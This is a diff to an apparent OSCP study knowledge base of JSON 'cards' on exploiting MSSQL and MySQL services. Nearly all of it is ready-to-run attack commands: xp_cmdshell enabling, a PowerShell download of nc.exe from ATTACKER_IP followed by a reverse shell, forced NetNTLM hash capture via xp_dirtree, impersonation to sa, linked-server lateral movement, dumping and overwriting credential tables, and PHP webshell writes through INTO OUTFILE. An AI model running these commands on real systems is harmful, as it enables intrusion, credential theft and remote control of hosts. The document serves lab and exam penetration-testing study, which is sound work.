@@ -5366,30 +5366,30 @@
   "env": "kali",
   "title": "MSSQL exploitation - xp_cmdshell, impersonation and hash capture (1433)",
   "objective": "Turn an MSSQL login into command execution on the host, a captured NetNTLM hash, or a higher-privileged database role.",
-  "description": "MSSQL is the most reliable database foothold on OSCP. Any login at all is worth testing, because the service account is frequently over-privileged and xp_cmdshell is one statement away.",
+  "description": "MSSQL is the most reliable database foothold on OSCP. Any login is worth testing: find out what you are, then take the route that matches - sysadmin to xp_cmdshell, impersonation up to sa, hash capture with no privilege at all, linked servers across an AD set. And the data itself is loot.",
   "ports": [
    "1433"
   ],
   "commands": [
    {
     "cmd": "impacket-mssqlclient '<DOMAIN>'/'<USER>':'<PASS>'@$IP -windows-auth",
-    "explanation": "Log in. Drop -windows-auth for a SQL login rather than a domain one. The xp_cmdshell shell runs as the service account, which usually holds SeImpersonatePrivilege - straight to a Potato"
+    "explanation": "Log in. Drop -windows-auth for a SQL login (sa, a local login). Everything below runs inside this session unless marked Kali"
    },
    {
-    "cmd": "enable_xp_cmdshell",
-    "explanation": "Run inside the mssqlclient session. Then xp_cmdshell whoami to confirm which account you are executing as"
+    "cmd": "SELECT SYSTEM_USER; SELECT IS_SRVROLEMEMBER('sysadmin');",
+    "explanation": "0. Where am I? 1 means sysadmin - go to the xp_cmdshell step. 0 means impersonation or hash capture first"
    },
    {
-    "cmd": "EXEC master..xp_dirtree '\\\\\\\\<KALI_IP>\\\\share',1,1",
-    "explanation": "Force the service account to authenticate to your SMB listener (sudo impacket-smbserver share . -smb2support) and capture its Net-NTLMv2 for hashcat -m 5600. Works without sysadmin. Poisoning is banned; a listener is not"
+    "cmd": "enable_xp_cmdshell; xp_cmdshell whoami /priv",
+    "explanation": "1. Sysadmin route. mssqlclient's helper enables xp_cmdshell; the whoami /priv shows the service account - SeImpersonatePrivilege there means a Potato privesc once you have the shell"
    },
    {
-    "cmd": "enum_impersonate",
-    "explanation": "List logins you are allowed to impersonate. EXECUTE AS LOGIN = sa is a one-line escalation when sa is listed"
+    "cmd": "nxc mssql $IP -u users.txt -p pwds.txt --local-auth --continue-on-success",
+    "explanation": "No login yet: spray SQL logins (--local-auth) or domain ones (drop it). nxc mssql ... -x whoami then runs a command without a session"
    }
   ],
   "expected": "mssqlclient prints a banner and an SQL> prompt on success, or Login failed for user. enable_xp_cmdshell prints a configuration changed notice. xp_dirtree hangs briefly and your responder prints a captured NetNTLM-v2 hash. enum_impersonate prints a table of logins or nothing.",
-  "interpretation": "Check what you are before you plan anything: a SELECT on IS_SRVROLEMEMBER for sysadmin returns 1 or 0 and decides your route. With sysadmin, enable xp_cmdshell and you have command execution as the SQL service account, which on lab builds is very often a local administrator or at least a SeImpersonate holder - which hands you straight to a potato privilege escalation. Without sysadmin you have two strong options before you give up. Impersonation is the first: enum_impersonate then EXECUTE AS LOGIN costs nothing and frequently gets you to sa. Hash capture is the second and is the one people forget - xp_dirtree pointed at your own SMB listener makes the service account authenticate to you, and that NetNTLM-v2 hash is crackable offline or relayable, with no database privilege required at all. Start a plain listener before you run it - impacket-smbserver, not Responder with poisoning on, which is prohibited - and remember the UNC path needs doubled backslashes through the shell. If xp_cmdshell is gone rather than merely off, you are not finished: OLE Automation procedures and a SQL Agent job both reach command execution, and the Agent job is the more reliable of the two on a hardened instance because it runs as the Agent service account. Check sp_linkedservers before you leave the host. A linked server runs your query on a different machine under whatever account the link was configured with, which on an AD set is a lateral move that needs no credential of its own and is frequently the intended path.\n\nTwo shortcuts worth knowing before the manual route. mssql_priv with ACTION=privesc walks the impersonation chain to sysadmin for you, and ACTION=rollback puts it back. And nxc -x runs a command straight out, enabling xp_cmdshell itself, which is quicker than an mssqlclient session when all you want is one command. The hand-written statements below still matter when the module is refused or when you need to see exactly what you changed.",
+  "interpretation": "A database is also loot: before building a shell, dump any users or credentials tables, because a reused password often beats the whole xp_cmdshell chain. Check what you are before you plan anything: a SELECT on IS_SRVROLEMEMBER for sysadmin returns 1 or 0 and decides your route. With sysadmin, enable xp_cmdshell and you have command execution as the SQL service account, which on lab builds is very often a local administrator or at least a SeImpersonate holder - which hands you straight to a potato privilege escalation. Without sysadmin you have two strong options before you give up. Impersonation is the first: enum_impersonate then EXECUTE AS LOGIN costs nothing and frequently gets you to sa. Hash capture is the second and is the one people forget - xp_dirtree pointed at your own SMB listener makes the service account authenticate to you, and that NetNTLM-v2 hash is crackable offline or relayable, with no database privilege required at all. Start a plain listener before you run it - impacket-smbserver, not Responder with poisoning on, which is prohibited - and remember the UNC path needs doubled backslashes through the shell. If xp_cmdshell is gone rather than merely off, you are not finished: OLE Automation procedures and a SQL Agent job both reach command execution, and the Agent job is the more reliable of the two on a hardened instance because it runs as the Agent service account. Check sp_linkedservers before you leave the host. A linked server runs your query on a different machine under whatever account the link was configured with, which on an AD set is a lateral move that needs no credential of its own and is frequently the intended path.\n\nTwo shortcuts worth knowing before the manual route. mssql_priv with ACTION=privesc walks the impersonation chain to sysadmin for you, and ACTION=rollback puts it back. And nxc -x runs a command straight out, enabling xp_cmdshell itself, which is quicker than an mssqlclient session when all you want is one command. The hand-written statements below still matter when the module is refused or when you need to see exactly what you changed.",
   "decision": [
    {
     "set": "done_find",
@@ -5428,12 +5428,40 @@
   ],
   "alternatives": [
    {
-    "cmd": "nxc mssql $IP -u '<USER>' -p '<PASS>' -M mssql_priv -o ACTION=privesc",
-    "explanation": "Walks the impersonation chain to sysadmin for you. ACTION=rollback undoes it when you are done"
+    "cmd": "EXEC sp_configure 'show advanced options',1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE;",
+    "explanation": "1a. Manual enable, for a client without the helper (sqsh, a web SQLi, a GUI). Then EXEC xp_cmdshell 'whoami'"
    },
    {
-    "cmd": "nxc mssql $IP -u '<USER>' -p '<PASS>' --local-auth -x 'whoami'",
-    "explanation": "Command execution without an interactive session; --local-auth for a SQL login, drop it for a domain one; -X runs PowerShell. Enables xp_cmdshell itself"
+    "cmd": "EXEC xp_cmdshell 'powershell -c \"iwr http://ATTACKER_IP/nc.exe -o C:\\Windows\\Temp\\nc.exe\"';",
+    "explanation": "1b. Pull nc.exe from your ~/evil server (cd ~/evil && sudo python3 -m http.server 80). Listener up first: nc -lvnp 443"
+   },
+   {
+    "cmd": "EXEC xp_cmdshell 'C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe';",
+    "explanation": "1c. The shell, as the SQL service account. Now whoami /priv and the Windows privesc tab"
+   },
+   {
+    "cmd": "SELECT DISTINCT b.name FROM sys.server_permissions a JOIN sys.server_principals b ON a.grantor_principal_id=b.principal_id WHERE a.permission_name='IMPERSONATE';",
+    "explanation": "2. Not sysadmin: who may you EXECUTE AS? (enum_impersonate does the same inside mssqlclient.) sa in the list is one statement from sysadmin"
+   },
+   {
+    "cmd": "EXECUTE AS LOGIN='sa'; SELECT IS_SRVROLEMEMBER('sysadmin');",
+    "explanation": "2a. Become the listed login, confirm the 1, then back to route 1. nxc -M mssql_priv -o ACTION=privesc walks the chain for you (ACTION=rollback undoes it)"
+   },
+   {
+    "cmd": "sudo impacket-smbserver share . -smb2support",
+    "explanation": "3. KALI, no privilege needed: a plain SMB listener to catch the service account's hash. Responder only in analyse mode (-A) on the exam - no poisoning"
+   },
+   {
+    "cmd": "EXEC master..xp_dirtree '\\\\ATTACKER_IP\\share',1,1;",
+    "explanation": "3a. Makes the SQL service account authenticate to your listener. Crack with hashcat -m 5600 hash.txt /usr/share/wordlists/rockyou.txt, then spray the password with nxc; relay instead if SMB signing is off"
+   },
+   {
+    "cmd": "EXEC sp_linkedservers; EXEC ('SELECT SYSTEM_USER') AT [<LINKED>]; EXEC ('xp_cmdshell ''whoami''') AT [<LINKED>];",
+    "explanation": "4. AD set: a linked server runs your query on the OTHER box as the account the link was built with - a lateral move with no credential of its own"
+   },
+   {
+    "cmd": "SELECT name FROM master..sysdatabases; USE '<DB>'; SELECT * FROM information_schema.tables;",
+    "explanation": "5. The data is loot too. Find the app database, then SELECT * from any users / credentials / config table - a reused password often beats the whole xp_cmdshell chain"
    },
    {
     "cmd": "EXEC sp_configure 'Ole Automation Procedures', 1; RECONFIGURE;",
@@ -5442,14 +5470,6 @@
    {
     "cmd": "USE msdb; EXEC dbo.sp_add_job @job_name='upd'; EXEC dbo.sp_add_jobstep @job_name='upd', @step_name='s', @subsystem='CmdExec', @command='<CMD>'; EXEC dbo.sp_add_jobserver @job_name='upd'; EXEC dbo.sp_start_job @job_name='upd';",
     "explanation": "A SQL Agent job runs as the Agent service account, often sa. The most reliable route on a locked-down instance"
-   },
-   {
-    "cmd": "SELECT distinct b.name FROM sys.server_permissions a INNER JOIN sys.server_principals b ON a.grantor_principal_id = b.principal_id WHERE a.permission_name = 'IMPERSONATE';",
-    "explanation": "Exactly who you may EXECUTE AS. If sa appears here you are one statement from sysadmin"
-   },
-   {
-    "cmd": "EXEC sp_linkedservers; EXEC ('xp_cmdshell ''whoami''') AT [<LINKED>];",
-    "explanation": "Linked servers execute on the OTHER host - one of the cleanest ways across an AD set"
    }
   ],
   "links": [
@@ -5458,7 +5478,8 @@
     "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-mssql-microsoft-sql-server/index.html"
    }
   ],
-  "priority": 20
+  "priority": 20,
+  "workflow": true
  },
  {
   "id": "v6-exp-oracle",
@@ -5776,30 +5797,30 @@
   "env": "kali",
   "title": "MySQL exploitation - file read, file write and a webshell (3306)",
   "objective": "Establish whether this MySQL login can read files off disk or write one into a directory that executes.",
-  "description": "MySQL gives no shell of its own. Its value is FILE privilege: reading any file the daemon can read, and writing one where a web server will run it.",
+  "description": "MySQL gives no shell of its own. Work it in order: orient, loot the data (app users tables and mysql.user hashes), then FILE privilege - read any file the daemon can read, write a webshell where the web server will run it.",
   "ports": [
    "3306"
   ],
   "commands": [
    {
-    "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>' -e 'SELECT user,host,authentication_string FROM mysql.user;'",
-    "explanation": "Dump the account table first. These hashes crack and the passwords are reused elsewhere"
+    "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>'",
+    "explanation": "Interactive session - everything below runs inside it. --skip-ssl because this MariaDB client refuses old servers with a TLS error. Try -u root with no -p first"
    },
    {
-    "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>' -e \"SELECT LOAD_FILE('/etc/passwd');\"",
-    "explanation": "Test file read. This is the FILE privilege check and costs one query"
+    "cmd": "SELECT version(), user(), current_user(), database(); SHOW GRANTS;",
+    "explanation": "0. Where am I? current_user() is the account privileges are checked against; SHOW GRANTS says in one line whether you hold FILE or ALL"
    },
    {
-    "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>' -e \"SELECT '<?php system(\\$_GET[0]); ?>' INTO OUTFILE '/var/www/html/s.php';\"",
-    "explanation": "Write a webshell. Only works when secure_file_priv is empty and you know the webroot"
+    "cmd": "SELECT user,host,authentication_string FROM mysql.user;",
+    "explanation": "1. The account table. Hashes go to hashcat -m 300 (MySQL 4.1+) and the passwords are reused for SSH and the web app"
    },
    {
-    "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>' -e 'SHOW VARIABLES LIKE \"secure_file_priv\";'",
-    "explanation": "Run this before the write - it tells you whether writing is possible at all and where to"
+    "cmd": "SHOW VARIABLES LIKE 'secure_file_priv';",
+    "explanation": "2. Decides the rest of the card: empty = write anywhere, a directory = only there, NULL = no file writing at all"
    }
   ],
   "expected": "The user table query prints a user, host and hash per row. LOAD_FILE returns the file contents or NULL when FILE privilege is missing. The OUTFILE write returns silently on success, or errors with --secure-file-priv. SHOW VARIABLES prints an empty value, a directory, or NULL for completely disabled.",
-  "interpretation": "Check secure_file_priv before anything else, because it decides the whole card in one line: empty means you can write anywhere, a directory means you can only write there and it is rarely useful, and NULL means file writing is off and only LOAD_FILE might remain. The webshell write needs the webroot path, so this card depends on web enumeration having found it - guessing /var/www/html wastes attempts on anything that is not a stock Debian build. Even with no FILE privilege the account table is worth taking every time, because the hashes crack quickly and MySQL passwords on lab boxes are reused for SSH and for the application. The UDF route to command execution exists and does work, but it needs a writable plugin directory and a compiled library, and on the exam it is almost always slower than finding the credential that MySQL just handed you and using it somewhere else. OUTFILE will not overwrite an existing file, so a write that appears to do nothing is often a name collision - pick a unique filename rather than assuming the privilege is missing. On Windows there is one further route worth knowing: writing a MOF file into the WMI mof directory gets it executed as SYSTEM on older builds, which turns a file write into the highest privilege on the box.",
+  "interpretation": "The data comes first because it is the usual win: application users tables carry plaintext or weakly hashed passwords that are reused for SSH and the admin panel, and if the hash will not crack you can overwrite it and log in. Check secure_file_priv before anything else, because it decides the whole card in one line: empty means you can write anywhere, a directory means you can only write there and it is rarely useful, and NULL means file writing is off and only LOAD_FILE might remain. The webshell write needs the webroot path, so this card depends on web enumeration having found it - guessing /var/www/html wastes attempts on anything that is not a stock Debian build. Even with no FILE privilege the account table is worth taking every time, because the hashes crack quickly and MySQL passwords on lab boxes are reused for SSH and for the application. The UDF route to command execution exists and does work, but it needs a writable plugin directory and a compiled library, and on the exam it is almost always slower than finding the credential that MySQL just handed you and using it somewhere else. OUTFILE will not overwrite an existing file, so a write that appears to do nothing is often a name collision - pick a unique filename rather than assuming the privilege is missing. On Windows there is one further route worth knowing: writing a MOF file into the WMI mof directory gets it executed as SYSTEM on older builds, which turns a file write into the highest privilege on the box.",
   "decision": [
    {
     "set": "done_find",
@@ -5839,31 +5860,57 @@
     "id": "v3-sa-36d",
     "title": "MySQL running as root - UDF",
     "why": "a root-running mysqld with FILE privilege is a privesc, not just a file write"
+   },
+   {
+    "id": "v6-exp-postgres",
+    "title": "PostgreSQL exploitation (5432)",
+    "why": "the Linux database that does give a shell - COPY FROM PROGRAM"
    }
   ],
   "alternatives": [
    {
-    "cmd": "mysql --skip-ssl -h $IP -u root -e 'SELECT version();'",
-    "explanation": "Default accounts first: root with no password, root:root, root:toor. --skip-ssl because this MariaDB client refuses old servers with a TLS error that looks like a wrong password"
+    "cmd": "SHOW DATABASES; USE '<DB>'; SHOW TABLES; DESCRIBE '<TABLE>';",
+    "explanation": "1a. Find the application database and its tables. Skip information_schema, mysql, performance_schema"
+   },
+   {
+    "cmd": "SELECT * FROM users; SELECT * FROM '<TABLE>' LIMIT 20;",
+    "explanation": "1b. Dump anything called users, accounts, admins, config, settings. Plaintext passwords and reusable hashes live here - record them in Loot"
+   },
+   {
+    "cmd": "UPDATE users SET password=MD5('Passw0rd!') WHERE username='admin';",
+    "explanation": "1c. Can't crack the app hash? Overwrite it with one you know (match the app's hash format - md5, sha1, or a bcrypt you generate) and log in to the web app as admin"
+   },
+   {
+    "cmd": "SELECT LOAD_FILE('/etc/passwd');",
+    "explanation": "3. File read - the FILE privilege test, one query. Then /etc/shadow if mysqld runs as root, app config files for more creds, ~/.ssh/id_rsa for users"
+   },
+   {
+    "cmd": "SELECT '<?php system($_GET[\"c\"]); ?>' INTO OUTFILE '/var/www/html/s.php';",
+    "explanation": "4. Webshell write, Linux. Needs secure_file_priv empty and the real webroot (web enum found it). OUTFILE will not overwrite - a write that does nothing is often a name collision"
+   },
+   {
+    "cmd": "SELECT LOAD_FILE('C:/xampp/apache/conf/httpd.conf');",
+    "explanation": "4a. Windows: read the web server config for the real DocumentRoot before guessing"
+   },
+   {
+    "cmd": "SELECT '<?php system($_GET[\"c\"]); ?>' INTO OUTFILE 'C:/xampp/htdocs/s.php';",
+    "explanation": "4b. Windows webshell write; then http://$IP/s.php?c=whoami"
+   },
+   {
+    "cmd": "\\! sh",
+    "explanation": "5. ONLY when you are in a mysql client running on the box itself (a shell you already have, or an app console): drops to a shell as the client user - not through a network session"
+   },
+   {
+    "cmd": "SELECT @@plugin_dir;",
+    "explanation": "6. mysqld running as root with FILE: the UDF route (see the privesc card linked below). Without a writable plugin directory it is closed"
    },
    {
     "cmd": "hydra -C /usr/share/seclists/Passwords/Default-Credentials/mysql-betterdefaultpasslist.txt -I mysql://$IP",
-    "explanation": "The default-credential combo list when the blank root fails"
-   },
-   {
-    "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>' -e 'SELECT @@plugin_dir;'",
-    "explanation": "Where a UDF library has to land. Without a writable plugin directory the UDF route is closed"
-   },
-   {
-    "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>' -e \"SELECT LOAD_FILE('C:/xampp/apache/conf/httpd.conf');\"",
-    "explanation": "On Windows, read the web server config to find the real webroot before guessing where to write"
-   },
-   {
-    "cmd": "mysql --skip-ssl -h $IP -u '<USER>' -p'<PASS>' -e 'SHOW GRANTS;'",
-    "explanation": "Says in one line whether you hold FILE at all, which decides the rest of this stage"
+    "explanation": "No login: the default-credential combo list after blank root, root:root, root:toor"
    }
   ],
-  "priority": 21
+  "priority": 21,
+  "workflow": true
  },
  {
   "id": "v6-exp-rdp",
